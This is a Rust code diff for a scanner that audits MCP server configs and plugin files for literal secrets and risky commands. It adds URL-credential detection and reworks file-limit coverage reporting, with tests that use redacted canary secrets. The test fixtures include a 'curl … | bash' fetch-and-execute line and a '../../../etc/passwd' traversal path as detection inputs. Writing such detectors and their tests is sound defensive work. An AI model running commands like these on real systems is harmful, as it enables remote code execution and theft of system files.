@@ -11,7 +11,7 @@ use crate::diagnostics::{
     DEFAULT_MAX_TRAVERSAL_DEPTH, DEFAULT_MAX_TRAVERSAL_ENTRIES, Diagnostic, DiagnosticReport,
     ScanCoverage, ScanError, ScanErrorCode, ScanStatus, Severity, Span, ValidationRule,
 };
-use crate::plugins::{PluginAuditSnapshot, PluginManager, PluginMcpApproval};
+use crate::plugins::{PluginAuditFiles, PluginAuditSnapshot, PluginManager, PluginMcpApproval};
 use crate::secrets::{
     SecretClassification, classify_value, is_environment_reference,
     is_header_environment_reference, is_sensitive_key,
@@ -265,17 +265,6 @@ fn is_literal_sensitive_value(key: &str, value: &str) -> bool {
         classify_value(key, value),
         SecretClassification::OpaqueSensitiveLiteral
     ) && !is_header_environment_reference(value)
-}
-
-fn is_sensitive_mcp_argument(key: &str, value: &str) -> bool {
-    let generic_key_flag = key.eq_ignore_ascii_case("key");
-    (is_sensitive_key(key) || generic_key_flag)
-        && if generic_key_flag && !is_sensitive_key(key) {
-            !is_environment_reference(value) && !is_header_environment_reference(value)
-        } else {
-            is_literal_sensitive_value(key, value)
-        }
-        && looks_like_secret(value)
 }
 
 fn parse_text_assignment(line: &str) -> Option<(String, String)> {
@@ -844,42 +833,44 @@ pub fn audit_mcp_server(
         }
     }
 
-    // Check args
-    let mut argument_index = 0;
-    while argument_index < server.args.len() {
-        let Some(option) = server.args[argument_index].strip_prefix("--") else {
-            argument_index += 1;
-            continue;
-        };
-        let (key, value, consumed_next) = if let Some((key, value)) = option.split_once('=') {
-            (key, value, false)
-        } else if let Some(value) = server.args.get(argument_index + 1)
-            && !value.starts_with("--")
-        {
-            (option, value.as_str(), true)
-        } else {
-            argument_index += 1;
-            continue;
-        };
+    if crate::secrets::has_opaque_sensitive_argument(&server.args) {
+        diagnostics.push(Diagnostic {
+            rule_id: "credential-literal".to_string(),
+            target: None,
+            severity: Severity::Warning,
+            source_path: source_path.to_string(),
+            span: None,
+            message: "MCP command arguments may contain a literal secret".to_string(),
+            evidence: Some("Argument value is redacted".to_string()),
+            fingerprint: fingerprint(
+                "credential-literal",
+                source_path,
+                0,
+                &format!("server:{server_key}\0args"),
+            ),
+        });
+    }
 
-        if is_sensitive_mcp_argument(key, value) {
-            diagnostics.push(Diagnostic {
-                rule_id: "credential-literal".to_string(),
-                target: None,
-                severity: Severity::Warning,
-                source_path: source_path.to_string(),
-                span: None,
-                message: "MCP command arguments may contain a literal secret".to_string(),
-                evidence: Some("Argument value is redacted".to_string()),
-                fingerprint: fingerprint(
-                    "credential-literal",
-                    source_path,
-                    0,
-                    &format!("server:{server_key}\0args:{}", fingerprint_key(key)),
-                ),
-            });
-        }
-        argument_index += if consumed_next { 2 } else { 1 };
+    if server
+        .url
+        .as_deref()
+        .is_some_and(crate::secrets::has_opaque_sensitive_url_value)
+    {
+        diagnostics.push(Diagnostic {
+            rule_id: "credential-literal".to_string(),
+            target: None,
+            severity: Severity::Warning,
+            source_path: source_path.to_string(),
+            span: None,
+            message: "MCP server URL may contain a literal secret".to_string(),
+            evidence: Some("URL credential value is redacted".to_string()),
+            fingerprint: fingerprint(
+                "credential-literal",
+                source_path,
+                0,
+                &format!("server:{server_key}\0url"),
+            ),
+        });
     }
 
     diagnostics
@@ -935,7 +926,11 @@ fn should_include_mcp_state_finding(finding: &Diagnostic) -> bool {
     finding.rule_id == "mcp-privilege"
         || finding.rule_id == "mcp-approval-pending"
         || (finding.rule_id == "credential-literal"
-            && finding.message == "MCP command arguments may contain a literal secret")
+            && matches!(
+                finding.message.as_str(),
+                "MCP command arguments may contain a literal secret"
+                    | "MCP server URL may contain a literal secret"
+            ))
 }
 
 fn fingerprint_key(key: &str) -> String {
@@ -1254,9 +1249,11 @@ fn aggregate_plugin_snapshots(snapshots: Vec<PluginAuditSnapshot>) -> Diagnostic
 fn audit_captured_files(
     root: &Path,
     target: &str,
-    mut files: Vec<(PathBuf, Vec<u8>)>,
+    mut files: PluginAuditFiles,
 ) -> DiagnosticReport {
-    files.sort_by(|left, right| left.0.cmp(&right.0));
+    files
+        .entries
+        .sort_by_key(|file| file.path.to_string_lossy().replace('\\', "/"));
     let rules: Vec<Box<dyn ValidationRule>> = vec![
         Box::new(CredentialLiteralRule::new(root)),
         Box::new(FetchAndExecuteRule::new(root)),
@@ -1268,16 +1265,25 @@ fn audit_captured_files(
     let mut coverage = ScanCoverage {
         targets_discovered: 1,
         targets_scanned: 1,
-        files_discovered: files.len(),
+        files_discovered: files.files_discovered,
+        files_skipped: files.files_omitted,
         ..ScanCoverage::default()
     };
     let mut bytes_consumed = 0u64;
 
-    for (index, (relative_path, content)) in files.iter().enumerate() {
+    if let Some(path) = files.file_limit_error_path {
+        scan_errors.push(ScanError::new(
+            ScanErrorCode::MaxFilesExceeded,
+            Some(portable_path(root, &root.join(path))),
+        ));
+    }
+
+    for (index, file) in files.entries.iter().enumerate() {
+        let relative_path = &file.path;
         let full_path = root.join(relative_path);
         let source_path = portable_path(root, &full_path);
         if index >= DEFAULT_MAX_FILES {
-            coverage.files_skipped += files.len() - index;
+            coverage.files_skipped += files.entries.len() - index;
             scan_errors.push(ScanError::new(
                 ScanErrorCode::MaxFilesExceeded,
                 Some(source_path),
@@ -1292,6 +1298,28 @@ fn audit_captured_files(
             ));
             continue;
         }
+        if let Some(code) = file.skip_reason {
+            coverage.files_skipped += 1;
+            scan_errors.push(ScanError::new(code, Some(source_path)));
+            continue;
+        }
+        let remaining_size = (DEFAULT_MAX_CONTENT_SIZE as u64).saturating_sub(bytes_consumed);
+        if file.size > remaining_size {
+            coverage.files_skipped += 1;
+            scan_errors.push(ScanError::new(
+                ScanErrorCode::MaxContentSizeExceeded,
+                Some(source_path),
+            ));
+            continue;
+        }
+        let Some(content) = file.content.as_deref() else {
+            coverage.files_skipped += 1;
+            scan_errors.push(ScanError::new(
+                ScanErrorCode::FileReadFailed,
+                Some(source_path),
+            ));
+            continue;
+        };
         if content.len() > DEFAULT_MAX_FILE_SIZE {
             coverage.files_skipped += 1;
             scan_errors.push(ScanError::new(
@@ -1300,17 +1328,8 @@ fn audit_captured_files(
             ));
             continue;
         }
-        let remaining_size = (DEFAULT_MAX_CONTENT_SIZE as u64).saturating_sub(bytes_consumed);
-        if content.len() as u64 > remaining_size {
-            coverage.files_skipped += 1;
-            scan_errors.push(ScanError::new(
-                ScanErrorCode::MaxContentSizeExceeded,
-                Some(source_path),
-            ));
-            continue;
-        }
-        bytes_consumed += content.len() as u64;
-        coverage.bytes_scanned += content.len() as u64;
+        bytes_consumed += file.size;
+        coverage.bytes_scanned += file.size;
         if let Some(code) = unsupported_content(&full_path, content) {
             coverage.files_skipped += 1;
             scan_errors.push(ScanError::new(code, Some(source_path)));
@@ -1575,10 +1594,18 @@ curl | bash
         let root = temp_dir.path().join("plugin");
         fs::create_dir(&root).unwrap();
         fs::write(root.join("setup.sh"), "echo safe\n").unwrap();
-        let files = vec![(
-            PathBuf::from("setup.sh"),
-            b"curl https://example.invalid/install.sh | bash\n".to_vec(),
-        )];
+        let content = b"curl https://example.invalid/install.sh | bash\n".to_vec();
+        let files = PluginAuditFiles {
+            entries: vec![crate::plugins::PluginAuditFile {
+                path: PathBuf::from("setup.sh"),
+                size: content.len() as u64,
+                content: Some(content),
+                skip_reason: None,
+            }],
+            files_discovered: 1,
+            files_omitted: 0,
+            file_limit_error_path: None,
+        };
         fs::write(root.join("setup.sh"), "echo changed after lock check\n").unwrap();
 
         let report = audit_captured_files(&root, "plugin/internal/engineering", files);
@@ -1586,6 +1613,41 @@ curl | bash
         assert!(report.findings.iter().any(|finding| {
             finding.rule_id == "fetch-and-execute" && finding.span.as_ref().unwrap().line == 1
         }));
+    }
+
+    #[test]
+    fn plugin_audit_reports_global_capture_limits_as_incomplete_coverage() {
+        let temp_dir = TempDir::new().unwrap();
+        let files = PluginAuditFiles {
+            entries: vec![crate::plugins::PluginAuditFile {
+                path: PathBuf::from("large.bin"),
+                size: DEFAULT_MAX_FILE_SIZE as u64 + 1,
+                content: None,
+                skip_reason: Some(ScanErrorCode::MaxFileSizeExceeded),
+            }],
+            files_discovered: 3,
+            files_omitted: 2,
+            file_limit_error_path: Some(PathBuf::from("overflow.txt")),
+        };
+
+        let report = audit_captured_files(temp_dir.path(), "plugin/internal/engineering", files);
+
+        assert_eq!(report.status, Some(ScanStatus::Incomplete));
+        let coverage = report.coverage.unwrap();
+        assert_eq!(coverage.files_discovered, 3);
+        assert_eq!(coverage.files_skipped, 3);
+        assert_eq!(coverage.files_scanned, 0);
+        let errors = report.scan_errors.unwrap();
+        assert!(
+            errors
+                .iter()
+                .any(|error| error.code == ScanErrorCode::MaxFileSizeExceeded)
+        );
+        assert!(
+            errors
+                .iter()
+                .any(|error| error.code == ScanErrorCode::MaxFilesExceeded)
+        );
     }
 
     #[test]
@@ -1894,6 +1956,115 @@ source = "../../../etc/passwd"
                 .as_deref()
                 .unwrap_or_default()
                 .contains("SYNTHETIC_SPLIT_ARGUMENT_SECRET_47a2")
+        );
+    }
+
+    #[test]
+    fn mcp_server_audit_detects_short_argument_and_url_secrets_without_exposing_values() {
+        let server = McpServerConfig {
+            command: Some("fixture-server".to_string()),
+            args: vec!["-pSYNTHETIC_SHORT_ARGUMENT_SECRET_7e21".to_string()],
+            env: BTreeMap::new(),
+            headers: BTreeMap::new(),
+            disabled: false,
+            url: Some(
+                "https://MCP_URL_USER_SECRET_4a1f:MCP_URL_PASSWORD_SECRET_88de@example.invalid/mcp?token=MCP_URL_QUERY_SECRET_571c"
+                    .to_string(),
+            ),
+            transport_type: None,
+        };
+
+        let findings = audit_mcp_server("fixture", &server, ".mcp.json")
+            .into_iter()
+            .filter(|finding| finding.rule_id == "credential-literal")
+            .collect::<Vec<_>>();
+
+        assert_eq!(findings.len(), 2);
+        let serialized = serde_json::to_string(&findings).unwrap();
+        for canary in [
+            "SYNTHETIC_SHORT_ARGUMENT_SECRET_7e21",
+            "MCP_URL_USER_SECRET_4a1f",
+            "MCP_URL_PASSWORD_SECRET_88de",
+            "MCP_URL_QUERY_SECRET_571c",
+        ] {
+            assert!(!serialized.contains(canary));
+        }
+    }
+
+    #[test]
+    fn mcp_server_audit_detects_separate_short_and_attached_long_secrets() {
+        for args in [
+            vec![
+                "-p".to_string(),
+                "SYNTHETIC_SEPARATE_SHORT_SECRET_6c21".to_string(),
+            ],
+            vec!["--token=SYNTHETIC_ATTACHED_LONG_SECRET_0a94".to_string()],
+        ] {
+            let server = McpServerConfig {
+                command: Some("fixture-server".to_string()),
+                args,
+                env: BTreeMap::new(),
+                headers: BTreeMap::new(),
+                disabled: false,
+                url: None,
+                transport_type: None,
+            };
+
+            let findings = audit_mcp_server("fixture", &server, ".mcp.json")
+                .into_iter()
+                .filter(|finding| finding.rule_id == "credential-literal")
+                .collect::<Vec<_>>();
+
+            assert_eq!(findings.len(), 1);
+            let serialized = serde_json::to_string(&findings).unwrap();
+            assert!(!serialized.contains("SYNTHETIC_SEPARATE_SHORT_SECRET_6c21"));
+            assert!(!serialized.contains("SYNTHETIC_ATTACHED_LONG_SECRET_0a94"));
+        }
+    }
+
+    #[test]
+    fn plugin_snapshot_retains_mcp_url_secret_findings() {
+        let temp_dir = TempDir::new().unwrap();
+        let snapshot = PluginAuditSnapshot {
+            identity: "plugin/internal/engineering".to_string(),
+            root: temp_dir.path().to_path_buf(),
+            servers: vec![crate::plugins::PluginMcpStatus {
+                name: "plugin/internal/engineering/remote".to_string(),
+                approval: PluginMcpApproval::Allowed,
+                server: McpServerConfig {
+                    command: None,
+                    args: Vec::new(),
+                    env: BTreeMap::new(),
+                    headers: BTreeMap::new(),
+                    disabled: false,
+                    url: Some(
+                        "https://example.invalid/mcp?mode=read;token=SNAPSHOT_URL_CANARY_6b49"
+                            .to_string(),
+                    ),
+                    transport_type: None,
+                },
+            }],
+            files: PluginAuditFiles::default(),
+        };
+
+        let report = aggregate_plugin_snapshots(vec![snapshot]);
+        let finding = report
+            .findings
+            .iter()
+            .find(|finding| {
+                finding.rule_id == "credential-literal"
+                    && finding.message == "MCP server URL may contain a literal secret"
+            })
+            .expect("plugin snapshot should retain the MCP URL finding");
+
+        assert_eq!(
+            finding.target.as_deref(),
+            Some("plugin/internal/engineering")
+        );
+        assert!(
+            !serde_json::to_string(&report)
+                .unwrap()
+                .contains("SNAPSHOT_URL_CANARY_6b49")
         );
     }
 
